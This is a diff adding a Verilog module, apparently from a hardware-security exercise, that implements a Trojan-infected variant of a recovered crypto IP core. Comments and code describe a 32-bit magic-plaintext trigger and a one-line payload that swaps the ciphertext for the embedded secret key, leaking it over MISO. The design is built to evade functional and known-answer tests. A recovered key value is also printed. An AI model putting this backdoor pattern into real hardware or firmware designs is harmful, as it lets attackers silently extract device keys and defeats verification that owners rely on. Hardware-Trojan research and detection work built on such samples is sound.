@@ -1,0 +1,85 @@
+// ============================================================================
+//  crypto_ip_trojan.v  -  Trojan-infected variant of the recovered crypto IP.
+//
+//  The datapath, interface and protocol are IDENTICAL to the golden
+//  crypto_ip.v; for every input except one secret "magic" plaintext the core
+//  behaves exactly like the clean device (same ciphertext, same latency, same
+//  BUSY timing, same decrypt).  This makes the Trojan invisible to functional
+//  testing, known-answer tests and side-by-side comparison on random inputs.
+//
+//  TRIGGER  (stealthy, specific):
+//     Encrypt mode (ENC_DEC==0) AND the 32-bit operand == MAGIC.
+//     With a 32-bit exact-match the probability of an accidental trigger on
+//     random traffic is 2^-32, so it never fires in normal operation, yet an
+//     attacker who knows MAGIC can arm it on demand.
+//
+//  PAYLOAD  (key exfiltration):
+//     When triggered, instead of the normal ciphertext the core parallel-loads
+//     the embedded secret round-key material KEY onto the shift register, so
+//     the very next read-out leaks the key over MISO.  The attacker recovers
+//     the device key with a single chosen-plaintext transaction.
+//     (The recovered whitening key is 0x47021ED8; see the RE writeup.)
+//
+//  HARDWARE COST / STEALTH:
+//     One 32-bit equality comparator + one 32-bit 2:1 mux on the result path.
+//     No extra flip-flops, no change to timing, BUSY or ICE_LED behaviour.
+// ============================================================================
+`default_nettype none
+
+module crypto_ip_trojan #(
+    parameter HEXDIR    = "../model",
+    parameter [31:0] MAGIC = 32'hA5A5_1234,  // secret trigger plaintext
+    parameter [31:0] KEY   = 32'h47021ED8    // exfiltrated secret (recovered key)
+)(
+    input  wire SCK, input wire RST_N, input wire MOSI, output wire MISO,
+    input  wire NORM_CS_N, input wire START, input wire ENC_DEC,
+    output wire BUSY, output wire ICE_LED
+);
+    reg [7:0] enc0 [0:255], enc1 [0:255], enc2 [0:255], enc3 [0:255];
+    reg [7:0] dec0 [0:255], dec1 [0:255], dec2 [0:255], dec3 [0:255];
+    initial begin
+        $readmemh({HEXDIR,"/lane0_enc.hex"}, enc0);
+        $readmemh({HEXDIR,"/lane1_enc.hex"}, enc1);
+        $readmemh({HEXDIR,"/lane2_enc.hex"}, enc2);
+        $readmemh({HEXDIR,"/lane3_enc.hex"}, enc3);
+        $readmemh({HEXDIR,"/lane0_dec.hex"}, dec0);
+        $readmemh({HEXDIR,"/lane1_dec.hex"}, dec1);
+        $readmemh({HEXDIR,"/lane2_dec.hex"}, dec2);
+        $readmemh({HEXDIR,"/lane3_dec.hex"}, dec3);
+    end
+
+    reg [31:0] sr;  reg miso_r;  assign MISO = miso_r;
+    reg        busy_r; reg [2:0] cnt;
+    assign BUSY = busy_r; assign ICE_LED = busy_r;
+
+    function [31:0] cipher; input [31:0] d; input dec; begin
+        if (!dec) cipher = { enc3[d[31:24]], enc2[d[23:16]], enc1[d[15:8]], enc0[d[7:0]] };
+        else      cipher = { dec3[d[31:24]], dec2[d[23:16]], dec1[d[15:8]], dec0[d[7:0]] };
+    end endfunction
+
+    // ---- Trojan trigger: pure combinational tap on the operand -------------
+    wire trig = (ENC_DEC == 1'b0) && (sr == MAGIC);
+
+    always @(posedge SCK) begin
+        if (!RST_N) begin
+            sr<=32'd0; miso_r<=1'b0; busy_r<=1'b0; cnt<=3'd0;
+        end else begin
+            if (busy_r) begin
+                cnt <= cnt + 3'd1;
+                if (cnt == 3'd3) begin
+                    // === only line that differs from the golden core ===
+                    sr     <= trig ? KEY : cipher(sr, ENC_DEC);
+                    busy_r <= 1'b0;
+                    cnt    <= 3'd0;
+                end
+            end else if (START) begin
+                busy_r <= 1'b1; cnt <= 3'd0;
+            end else if (!NORM_CS_N) begin
+                miso_r <= sr[31];
+                sr     <= {sr[30:0], MOSI};
+            end
+        end
+    end
+endmodule
+
+`default_nettype wire
